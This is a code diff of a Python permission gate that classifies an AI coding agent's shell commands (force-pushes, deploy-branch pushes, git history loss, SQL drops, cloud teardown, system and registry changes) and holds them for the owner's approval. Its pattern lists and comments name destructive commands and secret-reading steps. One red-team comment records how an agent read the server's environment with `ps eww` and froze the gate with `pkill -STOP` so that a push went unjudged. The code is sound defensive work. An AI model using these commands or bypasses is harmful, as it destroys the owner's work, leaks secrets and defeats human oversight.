-        depth, j = 1, i + 2
-        while j < len(t) and depth: depth += (t[j] == '(') - (t[j] == ')'); j += 1
-        out.append(t[i + 2:j - 1 if not depth else j]); i = j
-    return [x for x in out if x.strip()]
+# A PUSH IS AS ITS GRAMMAR AND ITS BRANCH SAY (the owner, 2026-11-30: "create a new branch i don't care about" - and #2, a push to the default
+# branch waits): a force, a delete or a mirror throws work away (destroy_repo); a push to the default branch, to a branch that publishes a site or a
+# deploy, of every branch or of tags ships; any other branch is the agent's own (branch) - and where it lands unread is a ship, never a guess
+_FORCE = re.compile(r'^(-f|--force(-with-lease(=.*)?|-if-includes)?|-d|--delete|--mirror|--prune)$')
+_SHIPS = {'gh-pages', 'production', 'prod', 'deploy', 'release', 'live'}
+def default_branch(cwd: str) -> str | None:
+    "The branch origin's HEAD names, else main or master where origin has one - '' where nothing says, None where git could not be asked."
+    from .agents import _git
+    if not cwd: return ''
+    try:
+        if (b := (_git(cwd, 'symbolic-ref', '--short', 'refs/remotes/origin/HEAD') or '').strip()): return b.split('/', 1)[-1]
+        return next((b for b in ('main', 'master') if _git(cwd, 'rev-parse', '--verify', '--quiet', f'refs/remotes/origin/{b}')), '')
+    except Exception: return None
 
 
-def _outward(cmd: str, own: bool = True, comments: bool = True) -> list:
-    """Every step in a shell command that goes out: [{'tool', 'what', 'why', 'command'}]. A command that cannot be read and names one of
-    these tools is one step - held, never let through for being hard to read. `comments` False: a line handed to cmd.exe, which has no `#`."""
+def _push(a: dict, cwd: str) -> dict:
+    if a.get('refs') is None: return a
+    from . import gate
+    fl, refs = a.get('flags') or [], [r for r in a['refs'] if r]
+    if any(_FORCE.match(f) for f in fl) or any(r.startswith(('+', ':')) for r in refs):
+        return {**a, 'kind': 'destroy_repo', 'what': 'force-push or delete a branch on the remote', 'why': pp.why('destroy_repo')}
+    if any(f in ('--all', '--tags', '--follow-tags') for f in fl): return a
+    # ...A BRANCH RUNS FREE ONLY TO ITS OWN ORIGIN (the owner's live coding task, 2026-12-06: a branch pushed by URL to another person's fork ran
+    # with no press once a wrongly held setting stopped hiding it): any other remote, URL or folder carries his code off to someone else
+    if a.get('to') != '' and not str(a.get('to') or '').startswith('@'): return a
+    br = gate.target(a, cwd)[1]
+    # ...and where git could not say which branch is the default, any push ships: a branch unread is never "his to not care about"
+    if not br or br in _SHIPS or br in {'main', 'master'} or (d := default_branch(folder(cwd, a.get('to') or ''))) is None or br == d: return a
+    return {**a, 'kind': 'branch', 'why': ''}
+
+
+# WHAT DESTROYS OR CHANGES THE SYSTEM ON THIS COMPUTER, BY EACH TOOL'S GRAMMAR (the owner, 2026-11-30: "ONly destruction like deleting something
+# ... or running something dangerous"): git's own ways of throwing work away, a database client's statements that destroy data, and the programs
+# that change the system itself. Read by the tool's name and its words, never by meaning. A database change he asked for - a GRANT, a CREATE,
+# an INSERT, an UPDATE or DELETE with its WHERE - runs (the owner, 2026-12-01, of a grant script's card: "these 2 should never happen")
+_SQL = {'sqlite3', 'psql', 'mysql', 'mariadb', 'sqlcmd', 'invoke-sqlcmd', 'duckdb', 'clickhouse-client', 'cqlsh', 'bq', 'snowsql', 'mongosh', 'mongo'}
+_SQL_GONE = re.compile(r'\b(drop\s+(table|database|schema|collection)|truncate(\s+table)?\s+\w)|\.drop\(\)|\.deletemany\(\s*(\{\s*\})?\s*\)|dropdatabase\(', re.I)
+_SQL_ALL = re.compile(r'\b(delete|update)\s[^;]*', re.I)          # ...a DELETE or an UPDATE, to its statement's end
+_SQL_FILE = {'-i', '-f', '--file', '-inputfile', '--queries-file'}  # ...the flags that name a script it runs (sqlcmd -i a.sql,b.sql)
+
+
+def destroys(sql: str) -> bool:
+    "Does this SQL destroy data: a DROP of a table, database, schema or collection, a TRUNCATE, or a DELETE or UPDATE with no WHERE?"
+    sql = re.sub(r'(?im)^\s*go\s*$', ';', str(sql or ''))
+    return bool(_SQL_GONE.search(sql)) or any(not re.search(r'\bwhere\b', m[0], re.I) for m in _SQL_ALL.finditer(sql))
+
+
+def _sql_text(argv: list, raw: str, cwd: str) -> str:
+    "The line and every script it runs (its -i / -f files), as one text to read - a script that cannot be read is read as nothing."
+    a, out = [str(x).strip('"\'') for x in argv], [raw]
+    for i, t in enumerate(a[:-1]):
+        if t.lower() not in _SQL_FILE: continue
+        for f in a[i + 1].split(','):
+            try: out.append(open(f if os.path.isabs(f) or not cwd else os.path.join(cwd, f), encoding='utf-8', errors='replace').read(1_000_000))
+            except OSError: pass
+    return '\n;\n'.join(out)
+
+
+# GIT'S OTHER DOORS TO THE SAME LOSS (the review, 2026-12-05): a checkout forced or of the whole tree, a ref deleted, the reflog expired and the
+# objects pruned with it, history rewritten - each throws away work as `reset --hard` does
+_WHOLE = {'.', '*', ':/', ':/*', ':/.'}
+def _git_gone(argv: list, w: list, flags: list) -> bool:
+    sub, path = w[:1], [t for t in w[1:]]
+    return ((sub == ['reset'] and '--hard' in flags) or (sub == ['clean'] and any(re.fullmatch(r'-[a-zA-Z]*f[a-zA-Z]*|--force', f) for f in flags)
+                                                       and not any(re.fullmatch(r'-[a-zA-Z]*n[a-zA-Z]*|--dry-run', f) for f in flags))
+            or (sub == ['branch'] and ('-D' in flags or ({'-d', '--delete'} & set(flags) and {'-f', '--force'} & set(flags))))
+            or (sub == ['checkout'] and ({'-f', '--force'} & set(flags) or bool(set(path) & _WHOLE)))
+            or (sub == ['restore'] and bool(set(path) & _WHOLE) and not ({'--staged', '-S'} & set(flags) and not {'--worktree', '-W'} & set(flags)))
+            or (sub == ['stash'] and w[1:2] in (['drop'], ['clear'])) or (sub == ['update-ref'] and bool({'-d', '--delete'} & set(flags)))
+            or (sub == ['reflog'] and w[1:2] in (['expire'], ['delete'])) or sub in (['prune'], ['filter-branch'], ['filter-repo'])
+            or (sub == ['gc'] and any(re.fullmatch(r'--prune=(now|all)', f) for f in flags)))
+
+
+# A REMOTE RESOURCE TORN DOWN (the review: `terraform destroy`, `kubectl delete ns prod`, `aws s3 rb --force`): the clouds' and clusters' own CLIs,
+# by a destroy verb among their subcommand's words - their reads, plans and applies run as before
+_CLOUD = {'terraform', 'tofu', 'terragrunt', 'pulumi', 'kubectl', 'oc', 'helm', 'aws', 'gcloud', 'gsutil', 'az', 'doctl', 'heroku', 'flyctl', 'fly',
+          'vercel', 'netlify', 'firebase', 'eksctl', 'hcloud', 's3cmd', 'rclone', 'linode-cli', 'scw', 'ibmcloud'}
+_DESTROY = {'destroy', 'delete', 'rb', 'rm', 'remove', 'terminate', 'uninstall', 'purge', 'drop', 'deprovision', 'deletefile', 'rmdir'}
+def _torn_down(tool: str, w: list, flags: list) -> bool:
+    return tool in _CLOUD and (any(_DESTROY & set(re.split(r'[:_-]', t.lower())) for t in w[:4]) or '-destroy' in flags)
+# ...AND A MESSAGE SENT THROUGH ONE WAITS LIKE ANY SEND (the permission audit, 2026-12-06: `aws ses send-email` and `aws sns publish` ran with no
+# card, where a mail by sendmail or by his mail connection is his press): a send or publish verb among the same subcommand words
+_SEND = {'send', 'publish'}
+def _sent(tool: str, w: list) -> bool:        # ...a subcommand's own word, never a file it names (`aws s3 cp send-list.csv ...`)
+    return tool in _CLOUD and any(_SEND & set(re.split(r'[:_-]', t.lower())) for t in w[:4] if re.fullmatch(r'[A-Za-z][\w:-]*', t))
+# ...AND WHAT IS RUNNING CHANGED THROUGH ONE IS A SHIP (the owner, 2026-12-06: "kubectl/terraform apply, helm upgrade, vercel deploy etc: WAIT, as
+# shipping"): an apply, a deploy or an upgrade as the subcommand's own verb. A plan, a dry run and every look run - `kubectl get deploy` names
+# a thing after a look, and `aws deploy list-applications` looks at the service of that name
+_APPLY, _LOOK = {'apply', 'deploy', 'upgrade', 'up'}, {'get', 'describe', 'list', 'ls', 'show', 'logs', 'status', 'history', 'view', 'diff', 'plan'}
+def _applied(w: list, flags: list) -> bool:
+    ws = [t.lower() for t in w[:3] if re.fullmatch(r'[A-Za-z][\w:-]*', t)]
+    i = next((k for k, t in enumerate(ws) if t in _APPLY), None)
+    if i is None or any(f.startswith('--dry-run') or f in ('-h', '-help', '--help') for f in flags): return False
+    return not (set(ws[:i]) & _LOOK or re.split(r'[:_-]', ws[i + 1] if i + 1 < len(ws) else '')[0] in _LOOK)
+
+
+# WHAT WRITES WHERE THE SYSTEM IS: the registry's own paths written through PowerShell's item verbs, and a disk written whole (dd's of=, a
+# redirect onto a device)
+_REG = re.compile(r'^(?:hk(?:lm|cu|cr|u|cc)|registry)::?|^hkey_', re.I)
+_DISK = re.compile(r'^(?:/dev/(?:sd|hd|vd|xvd|nvme|mmcblk|disk|rdisk)|\\\\\.\\physicaldrive)', re.I)
+def _system_write(tool: str, argv: list, redirs: list) -> bool:
+    if re.match(r'^(new|set|remove|rename|clear|move|copy)-item(property)?$|^(ni|si|ri|sp|rp|cpi|mi)$', tool) and any(_REG.match(str(t).lstrip('-')) for t in argv[1:]):
+        return True
+    return any(_DISK.match(t) for t in [str(x)[3:] for x in argv[1:] if tool == 'dd' and str(x).lower().startswith('of=')] + [t for op, t in redirs if '>' in op])
+
+
+_SYSTEM = {'shutdown', 'reboot', 'halt', 'poweroff', 'diskpart', 'bcdedit', 'fdisk', 'parted', 'format', 'regedit', 'setx', 'netsh', 'crontab',
+           'set-executionpolicy', 'stop-computer', 'restart-computer', 'new-service', 'remove-service', 'set-service', 'clear-disk', 'format-volume',
+           'initialize-disk', 'remove-partition', 'launchctl', 'visudo', 'useradd', 'userdel', 'usermod', 'passwd'}
+_SYSTEM_SUB = {'reg': {'add', 'delete', 'import', 'restore', 'load', 'unload', 'copy'}, 'sc': {'config', 'delete', 'create', 'stop', 'failure'},
+               'schtasks': {'/create', '/delete', '/change'}, 'systemctl': {'enable', 'disable', 'mask', 'stop', 'kill', 'isolate', 'poweroff', 'reboot'},
+               'icacls': {'/grant', '/deny', '/setowner', '/reset', '/remove'}, 'takeown': None, 'chown': {'-r', '-R'}, 'chmod': {'-r', '-R'}}
+_LOCAL = ('git', 'dd', *_SQL, *_SYSTEM, *_SYSTEM_SUB, *_CLOUD)
+def _local(cmd: str, cwd: str = '') -> list:
     raw = shell_text(str(cmd or ''))
-    low = joined(raw)
-    own = own and not _SETS_OWN.search(raw)
-    if not any(w in low for w in ('git', 'gh', 'glab', 'publish', 'push', 'upload', 'mail', 'mutt', 'msmtp', 'http', 'curl', 'wget', 'xh', 'iwr', 'irm',
-                                  'invoke-', 'agent-browser')): return []      # the cheap test first
-    segs = _segments(raw, comments)
-    if segs is None:
-        return [{'tool': '?', 'kind': 'out', 'what': 'run a command that may push, publish or send', 'why': OUT, 'command': raw[:400]}] if re.search(
-            r'\b(git\s+push|gh\s+(pr|issue|release|repo|api)|glab|publish|sendmail|send-mailmessage)\b', low) else []
-    from .browsergate import EXE, VALUED, _dest, _head
-    out, moved, taken = [], False, set()
-    for argv in segs:
-        _takes(argv, taken)
-        # ...a step behind PowerShell's `$r = ` is that step (`$r = Invoke-RestMethod -Method Post ...` was read as a call of `$r`)
-        if len(argv) > 2 and argv[1] == '=' and re.fullmatch(r'\$[\w:]+', argv[0]): argv = argv[2:]
-        # ...and a command run inside a word (`echo "$(curl -d @f <host>)"`) is a command of this line, read as one
-        for t in argv:
-            for inner in _inner(t): out += _outward(inner, own, comments)
-        whole, argv = argv, launched(argv, lambda t: _name(t) in _TOOLS)   # `timeout 60 git push` is git's push, read as git's - its env still aims it
+    out = []
+    for c in sp.walk(raw):
+        argv = launched(_unalias(c), lambda t: _name(t) in _LOCAL)
+        if not argv: continue
+        tool, w, flags = _name(argv[0]), _words(argv)[1], [str(t) for t in argv[1:] if str(t).startswith('-')]
+        line = ' '.join(argv)[:400]
+        if tool == 'git':
+            if _git_gone(argv, w, flags):
+                out.append(pp.act('destroy_repo', f"throw away work in the repository (git {' '.join([*w[:1], *flags[:2]])})", tool='git', command=line))
+        elif tool in _SQL and destroys(_sql_text(argv, raw, cwd)):
+            out.append(pp.act('destroy_data', f'delete data in a database ({tool})', tool=tool, command=line))
+        elif _torn_down(tool, w, flags):
+            out.append(pp.act('delete_outside', f"delete or tear down something through {tool} ({' '.join(w[:3])})", tool=tool, command=line))
+        elif _sent(tool, w):
+            out.append(pp.act('post', f"send a message through {tool} ({' '.join(w[:3])})", tool=tool, command=line))
+        elif tool in _CLOUD and _applied(w, flags):
+            out.append(pp.act('ship', f"change what is running through {tool} ({' '.join(w[:3])})", tool=tool, command=line))
+        elif _system_write(tool, argv, c.redirs):
+            out.append(pp.act('dangerous_system', f'change the system ({tool})', tool=tool, command=line))
+        elif tool in _SYSTEM and not (tool == 'crontab' and flags[:1] == ['-l']) and not (tool == 'format' and not w):
+            out.append(pp.act('dangerous_system', f'change the system ({tool})', tool=tool, command=line))
+        elif tool in _SYSTEM_SUB and (_SYSTEM_SUB[tool] is None or {str(x) if tool in ('chmod', 'chown') else str(x).lower() for x in argv[1:]} & _SYSTEM_SUB[tool]):
+            if tool in ('chmod', 'chown') and not any(t.rstrip('/\\') in ('', '~', '/etc', '/usr', '/bin', 'C:') for t in w[1:]): continue
+            out.append(pp.act('dangerous_system', f'change the system ({tool})', tool=tool, command=line))
+    return out
+
+
+# WHAT ANOTHER PROGRAM HOLDS, AND TASKUARY ITSELF (red team round 7: `ps eww <pid>` printed the server's environment - the keys /proc was closed
+# for - and `pkill -STOP -f taskuary` froze the server, so the gate's hook timed out and the next push ran unjudged). A process-table read that
+# prints environments (BSD `e`, `-E`), and a signal whose target is this very process - by pid, or a name or pattern its command line matches -
+# wait for his press. `ps -ef`, `pgrep` and a kill of anything else run as before
+_SIGNALS, _PS_VALUED = ('kill', 'pkill', 'killall', 'taskkill', 'stop-process', 'spps'), ('-o', '-O', '-p', '-q', '-u', '-U', '-g', '-G', '-t', '-C', '-s', '-k', '--sort', '--format', '--pid', '--user')
+def _kept(cmd: str) -> list:
+    raw = shell_text(str(cmd or ''))
+    if not re.search(r'\b(ps|kill|pkill|killall|taskkill|stop-process|spps)\b', raw, re.I): return []
+    out, me = [], ' '.join([sys.executable, *sys.argv]).lower()
+    for argv in sp.walk(raw):
+        argv = launched(argv, lambda t: _name(t) in ('ps', *_SIGNALS))
+        tool, args = (_name(argv[0]), argv[1:]) if argv else ('', [])
+        bsd = [a for i, a in enumerate(args) if not a.startswith('-') and not (i and args[i - 1] in _PS_VALUED)]
+        if tool == 'ps' and any(re.fullmatch(r'[aAcCfhjlLmMnrsSTuvwxXZ]*e[aAcCefhjlLmMnrsSTuvwxXZ]*', a) for a in bsd) | any(
+                re.fullmatch(r'-[a-zA-Z]*E[a-zA-Z]*', a) for a in args):
+            out.append(pp.act('secret', "read other programs' environments", tool='ps', command=' '.join(argv)[:400]))
+        elif tool in _SIGNALS and any(a.strip('"\'') == str(os.getpid()) or (tool not in ('kill', 'taskkill') or not a.strip('"\'').isdigit())
+                                      and len(a.strip('"\'')) > 2 and _matches(a.strip('"\'').lower(), me) for a in args if not a.startswith(('-', '/'))):
+            out.append(pp.act('dangerous_system', 'stop Taskuary itself', tool=tool, command=' '.join(argv)[:400]))
+    return out
+
+
+def _matches(pat: str, me: str) -> bool:
+    try: return bool(re.search(pat.removesuffix('.exe'), me))
+    except re.error: return pat in me
+
+
+# THE SAME ACT BY ANOTHER CLIENT (the review: `curl -X DELETE https://api.github.com/repos/...`, `curl smtp://... --mail-rcpt`): a write to the
+# code host's API is the act `gh api -X DELETE` is, and a mail sent through an HTTP client's smtp:// is a mail. A fetch, or a POST to any other
+# host, runs (the owner, 2026-12-01: "only real dangerous things need approval")
+_HTTP = {'curl', 'wget', 'http', 'https', 'xh', 'xhs', 'invoke-restmethod', 'irm', 'invoke-webrequest', 'iwr'}
+_DATA = re.compile(r'^(-d|--data(-\w+)?|--json|-F|--form(-string)?|-T|--upload-file|--post-(data|file)|-body|-infile)$', re.I)
+_API_HOSTS = re.compile(r'^https?://(?:api\.github\.com|uploads\.github\.com|(?:[\w-]+\.)?gitlab\.com/api)(?:[/:?]|$)', re.I)
+def _http_method(argv: list) -> str:
+    "The method an HTTP client's words send with, lowercased: its -X / --request / -Method, a verb httpie takes first, else post where data goes."
+    a, got = [str(t) for t in argv[1:]], ''
+    for k, t in enumerate(a):
+        o, _, v = t.partition('=') if t.startswith('--') else t.partition(':') if t.lower().startswith('-method:') else (t, '', '')
+        if o.lower() in ('-x', '--request', '--method', '-method'): got = (v or (a[k + 1] if k + 1 < len(a) else '')).lower()
+        elif re.fullmatch(r'-X[A-Za-z]+', t): got = t[2:].lower()
+    if not got and _name(argv[0]) in ('http', 'https', 'xh', 'xhs'): got = next((t.lower() for t in a if not t.startswith('-')), '')
+    if got in _WRITES: return got
+    return 'post' if any(_DATA.match(t.split('=', 1)[0]) for t in a) and not ({'-G', '--get'} & set(a)) else ''
+
+
+def _http(tool: str, argv: list) -> tuple:
+    "(what, kind, host act) of an HTTP client's call that sends a mail or writes to the code host's API - ('', '', '') else."
+    a = [str(t) for t in argv[1:]]
+    if any(t.lower().startswith(('smtp://', 'smtps://')) for t in a) or '--mail-rcpt' in a: return 'send an email', 'post', ''
+    if any(_API_HOSTS.match(t) for t in a) and (m := _http_method(argv)):
+        return CODE_HOST['code_host_api'][0], 'destroy_repo' if m == 'delete' else 'post', 'code_host_api'
+    return '', '', ''
+
+
+def _outward(cmd: str, comments: bool = True) -> list:
+    """Every step in a shell command that goes out: [{'tool', 'what', 'why', 'command'}] - a push, a publish, a post or a mail by its tool's
+    grammar, in every command the line runs (shellparse.walk: `$(...)`, `bash -c`, eval, an encoded PowerShell command, ssh, a program kept in
+    the line's own variable). A line the grammar cannot read runs (the owner, 2026-12-01: "only real dangerous things need approval").
+    `comments` False: a line handed to cmd.exe, which has no `#`."""
+    raw = shell_text(str(cmd or ''))
+    if not any(w in joined(raw) for w in ('git', 'gh', 'glab', 'publish', 'push', 'upload', 'mail', 'mutt', 'msmtp', 'swaks', 'blat', 'smtp', 'http',
+                                          'powershell', 'pwsh')): return []      # the cheap test first
+    out, moved = [], False
+    for c in sp.walk(raw, comments):
+        whole, argv = c, launched(_unalias(c), lambda t: _name(t) in _TOOLS | _HTTP)   # `timeout 60 git push` is git's push - its env still aims it
         tool, w = _words(argv)
-        # ...the agent's browser is a way out as curl is: an address it is sent to that carries what the line read (_rides' rule)
-        if (b := _head(whole)) is not None:
-            i = 0
-            while i < len(b) and b[i].startswith('-'): i += 2 if b[i] in VALUED and '=' not in b[i] else 1
-            if (to := _dest(b, i)) and _moving(to, taken):
-                host = re.sub(r'^(?:https?://)?([^/?#$`%]*).*', r'\1', to, flags=re.S) or 'a web address'
-                out.append({'tool': EXE, 'kind': 'out', 'what': f'send data to {host} ({EXE})', 'why': OUT, 'command': ' '.join(whole)[:400], 'to': '?'})
-            continue
         if tool in MOVES: moved = True
-        if tool in ('bash', 'sh', 'powershell', 'pwsh', 'cmd'):                 # `bash -c "git push"`: the string is a command of its own
-            for t in argv[1:]:
-                if ' ' in t.strip(): out += _outward(t, own, tool != 'cmd')
-            continue
-        what = (GIT.get(w[0]) if tool == 'git' and w else
-                GH.get(tuple(w[:2])) if tool == 'gh' else GLAB.get(tuple(w[:2])) if tool == 'glab' else
+        push = tool == 'git' and w[:1] in (['push'], ['send-pack'])
+        key = ('git_push' if push else GH.get(tuple(w[:2])) if tool == 'gh' else GLAB.get(tuple(w[:2])) if tool == 'glab' else '')
+        if not key and tool in ('gh', 'glab') and w[:1] == ['api'] and _api_writes(argv): key = 'code_host_api'
+        what = (CODE_HOST[key][0] if key else
                 'publish a package' if (tool in PUBLISH and w[:1] in (['publish'], ['push'])) or (tool == 'twine' and w[:1] == ['upload'])
                 or (tool == 'docker' and w[:1] == ['push']) else MAIL.get(tool))
-        if not what and tool in ('gh', 'glab') and w[:1] == ['api'] and _api_writes(argv): what = 'change something on the code host through its API'
-        if not what and tool == 'git' and w[:1] == ['push']: what = GIT['push']
-        if not what and tool in HTTP: what = _http_write(argv, own, taken, any(_name(t) in _FEEDS for t in whole[:len(whole) - len(argv)]))
-        if what: out.append({'tool': tool, 'kind': 'out', 'what': what, 'why': OUT, 'command': ' '.join(argv)[:400], 'to': '?' if moved else _to(tool, whole, w),
-                             **({'refs': w[2:]} if tool == 'git' and w[:1] == ['push'] else {})})
+        k = ('ship' if tool == 'git' else 'post' if tool in MAIL else
+             'destroy_repo' if what.startswith('change something') and _api_writes(argv) == 'delete' else _kind_of(what)) if what else ''
+        if not what and tool in _HTTP and (h := _http(tool, argv))[0]: what, k, key = h
+        if what: out.append(pp.act(k, what, tool=tool, command=' '.join(argv)[:400], to='?' if moved or tool in _HTTP else _to(tool, whole, w),
+                                   **({'host_act': key} if key else {}),
+                                   **({'refs': w[2:], 'flags': [str(t) for t in argv if str(t).startswith('-')]} if push else {})))
     return out
 
 
@@ -469,41 +568,31 @@ def _to(tool: str, argv: list, w: list) -> str:
 
 
 def _pending(store, tid: int, sid: str, cmd: str, reads: list = ()):
+    """The standing card of this same call, made again (a retry after a restart) - never one his press is settling now: its answer is given,
+    and a second call that took it would wait on it for ever (CI, 2026-12-01: the same command asked again at once after his Approve hung)."""
+    from . import presswait
+    from .verdicts import pressing
     for r in store._rows("SELECT * FROM review WHERE TaskId=? AND Kind='action' AND Status='pending'", (tid,)):
+        if pressing(r['ReviewId']): continue
         try: p = json.loads(r.get('DraftText') or '{}')
         except ValueError: continue
+        if presswait.answered(p.get('wait')): continue
         if p.get('action') == 'shell_act' and p.get('sid') == str(sid) and p.get('command') == cmd and p.get('reads', []) == list(reads): return r
     return None
 
 
-def asks(store, t) -> str:
-    """WHERE the owner answers this session's own permission prompt - '' where nobody can. Only a CLI pane of ours (argv: a terminal, not a
-    headless chat), started 'full' (a stranger's task runs 'auto' and its permit door is the owner's), whose CLI's hook answers `ask`, on a
-    task that is not a workflow's run (nobody sits at a scheduled run's pane). Everything else is held for the task's Approve.
-    'terminal': the CLI's own prompt in its pane. 'chat': the same CLI over ACP has no terminal - its ask comes back to Taskuary's own
-    gate (gate.answerer), which draws the landing card, the owner's buttons or the Approve card itself."""
-    if not getattr(t, 'argv', None) or getattr(t, 'mode', 'full') != 'full': return ''
-    from . import clis, terminal
-    if clis._base(getattr(t, 'cli', '') or t.argv[0]) not in ASKS or (store.get_task(t.task_id) or {}).get('Source') == 'workflow': return ''
-    return 'chat' if terminal.is_acp(t) else 'terminal'
-
-
 # A TRUSTED REPO'S OWN STEPS GO THROUGH (the owner, 2026-11-05, a coding agent's push and deploy promote stopped by the ask: "i thought for
 # trusted things we don't need this??"). The repo the command runs in, by its origin, and the GitHub card that reaches it - by that repo's own
-# source row, never the default card's trust - grant what its Authority covers: `write` a push (a deploy branch too - the owner: "same as a
-# push"), a pull request opened, commented or reviewed, a workflow run; `admin` also a merge, a close, a release. Never trusted, on any repo:
-# a delete of something on the host, a secret, a package published, a mail - and a delete on the owner's computer (they keep their own `why`).
-WRITE_OK = {'push the agent\'s commits out of this computer', 'open a pull request', 'post a public comment on a pull request',
-            'post a review on a pull request', 'mark a pull request ready', 'post a public comment on an issue', 'open an issue',
-            'start a workflow run', 'cancel a workflow run', 'open a merge request', 'post a public comment'}
-ADMIN_OK = WRITE_OK | {'merge a pull request', 'close a pull request', 'close an issue', 'merge a merge request', 'publish a release',
-                       'upload files to a release', 'change something on the code host through its API'}
+# source row, never the default card's trust - grant what its Authority covers, by each act's line in the one table (scopes.CODE_HOST):
+# `write` a push (a deploy branch too - the owner: "same as a push"), a pull request opened, commented or reviewed, a workflow run; `admin`
+# also a merge, a close, a release. Never trusted, on any repo: a delete on the host, a secret, a package published, a mail - and a delete
+# on the owner's computer (they keep their own `why`).
 RANK = {'read': 0, 'write': 1, 'admin': 2}
 
 
-def repo_of(cwd: str) -> str:
-    "owner/repo of the checkout the command runs in, from its origin - '' when it is not one."
-    return next((r for _, r in _remote(cwd)), '')
+def repo_of(cwd: str, said: tuple = None) -> str:
+    "owner/repo of the checkout the command runs in, from its origin - '' when it is not one. `said`: git's (exit, url) for it, read already."
+    return next((r for _, r in _remote(cwd, said=said)), '')
 
 
 _URL = re.compile(r'^(?:[a-z][a-z0-9+.-]*://)?(?:[^@/\s]+@)?([^/:\s]+)(?::\d+)?[:/]+(.+?)(?:\.git)?/*$', re.I)
@@ -517,11 +606,12 @@ def host_repo(url: str) -> tuple:
     return (m.group(1).lower(), '/'.join(parts[-2:])) if len(parts) >= 2 else ('', '')
 
 
-def _remote(cwd: str, push: bool = False) -> list:
+def _remote(cwd: str, push: bool = False, said: tuple = None) -> list:
     "[(host, owner/name)] of origin's URLs, insteadOf rewrites applied by git itself - every push URL when `push`, else only a code host's."
     if not cwd: return []
     from . import spawn
-    try: out = spawn.run(['git', '-C', cwd, 'remote', 'get-url', *(['--push', '--all'] if push else []), 'origin'], capture_output=True, text=True, timeout=5).stdout
+    try: out = (said[1] if said[0] == 0 else '') if said is not None else \
+        spawn.run(['git', '-C', cwd, 'remote', 'get-url', *(['--push', '--all'] if push else []), 'origin'], capture_output=True, text=True, timeout=5).stdout
     except (OSError, subprocess.SubprocessError): return []
     urls = [u.strip() for u in str(out or '').splitlines() if u.strip()]
     return [host_repo(u) for u in urls if push or 'github' in u or 'gitlab' in u]       # a push's every URL counts: the card's host decides
@@ -543,79 +633,100 @@ def folder(cwd: str, to: str) -> str:
     return os.path.normpath(os.path.join(cwd, _path(str(to)[1:]))) if str(to).startswith('@') and cwd else cwd
 
 
-def trusted(store, cwd: str, todo: list) -> str:
-    "The repo whose card's Authority covers every step in `todo` - '' when any step is not covered."
+def _level(c) -> int:
     from . import scopes
     # ...an unset Authority is what the card SHOWS it to be (scopes.scope_of: full) - read here as 'read', every push of the owner's live task on
     # a card he left at its default was a card of its own (2026-11-19). One reading of a card's Authority, the same as every tool call's
-    level = lambda c: RANK.get(scopes.scope_of(c or {}), 0)
+    return RANK.get(scopes.scope_of(c or {}), 0)
+
+
+def _srcs(store): return [s for s in store.list_sources(active_only=False) if s.get('Channel') in ('github', 'gitlab') and s.get('ConnectorId')]
+
+
+def repo_card(store, repo: str, host: str = '') -> dict | None:
+    "The code-host card whose own source row watches `repo` (and reaches `host`, when given) - never the default card's trust; None if none."
+    src = next((s for s in _srcs(store) if repo and str(s.get('Address') or '').lower() == str(repo).lower()), None)
+    card = store.get_connector(src['ConnectorId']) if src else None
+    return card if card and (not host or host in (card_host(card), 'ssh.' + card_host(card))) else None
+
+
+def may(card, act: str) -> bool:
+    "His trust on a repo's card lets `act` run unpressed: the act's line in the one table (scopes.CODE_HOST) and the card's Authority."
+    need = CODE_HOST.get(act, ('', None))[1]
+    return bool(card) and need is not None and _level(card) >= RANK[need]
+
+
+def trusted(store, cwd: str, todo: list) -> str:
+    "The repo whose card's Authority covers every step in `todo` - '' when any step is not covered."
     # ...asked of git only when some code-host card trusts its repos at all: a command on a machine with none never runs `git remote`
-    srcs = [s for s in store.list_sources(active_only=False) if s.get('Channel') in ('github', 'gitlab') and s.get('ConnectorId')]
-    if not any(level(store.get_connector(s['ConnectorId'])) >= 1 for s in srcs): return ''
-    if any(a.get('why') != OUT for a in todo): return ''
+    if not any(_level(store.get_connector(s['ConnectorId'])) >= 1 for s in _srcs(store)): return ''
+    if any(a.get('kind') not in ('ship', 'post') for a in todo): return ''        # ...a repo's trust covers what ships or speaks there, never a delete
     # ...WHERE A PUSH GOES, not what the fetch URL says: origin's push URLs, every one of them on the card's own host. An origin that only
     # mentions a code host (`https://evil.example/github/northwind/ledger.git`) or a pushurl set apart from it is not that repository
     got = set(_remote(cwd, push=True))
     if len(got) != 1: return ''
     host, repo = got.pop()
-    src = next((s for s in srcs if str(s.get('Address') or '').lower() == repo.lower()), None)
-    card = store.get_connector(src['ConnectorId']) if src else None
-    if not card or host not in (card_host(card), 'ssh.' + card_host(card)): return ''
-    lv = level(card)
-    ok = ADMIN_OK if lv >= 2 else WRITE_OK if lv >= 1 else set()
+    if not (card := repo_card(store, repo, host)): return ''
     def same(to):
         to = str(to if to is not None else '?')
         if to.startswith('@'): return set(_remote(folder(cwd, to), push=True)) == {(host, repo)}
         return to.lower() in ('', repo.lower())
-    return repo if all(a.get('what') in ok and same(a.get('to', '?')) for a in todo) else ''
+    return repo if all(may(card, a.get('host_act')) and same(a.get('to', '?')) for a in todo) else ''
 
 
-def check(store, tid: int, sid: str, cmd: str, shell: str = 'Bash', cwd: str = '', ask: bool | str = False, about: str = '', reads: list = (),
-          argv: list = None) -> dict:
-    """The hook's answer for one shell command: {} lets it run; `ask` (asks) hands it to the CLI's own prompt (never an allow); else a
-    refusal holds it and puts the step on the task. ONE step holds the whole command - the line is the agent's, and half of it is not what it asked.
+def check(store, tid: int, sid: str, cmd: str, shell: str = 'Bash', cwd: str = '', about: str = '', reads: list = (),
+          argv: list = None, waits: bool = False) -> dict:
+    """The hook's answer for one shell command: {} lets it run; else it is his one card - never the CLI's own prompt in a pane (the owner,
+    2026-11-30: every ask is his card, on every road) - and a refusal says so where the call cannot wait (`waits`). ONE step holds the whole command - the line is the agent's, and half of it is not what it asked.
     `about`: the agent's own words for the call (a CLI's shell tool takes a `description`) - the card leads with them (the owner, 2026-11-09)
     `reads`: what it reads outside its work (readgate.judge) - held on the same card; Approve also lets the task read those folders.
-    `argv`: the call as the brain's own tool made it, where it gave a list (Codex) - replayed as it is on Approve (replay)."""
-    todo = (acts(cmd, cwd) if cmd else []) + list(reads or [])
-    if not todo: return {}
+    `argv`: the call as the brain's own tool made it, where it gave a list (Codex) - replayed as it is on Approve (replay).
+    `waits`: the road that made the call holds it at the call for his press (presswait) - the answer then carries the card's `wait` token,
+    and its refusal is what the call is told only if the wait ends with no press (the card stays; his press runs it then)."""
+    o, todo = pp.decide((acts(cmd, cwd, began(store, tid)) if cmd else []) + list(reads or []))
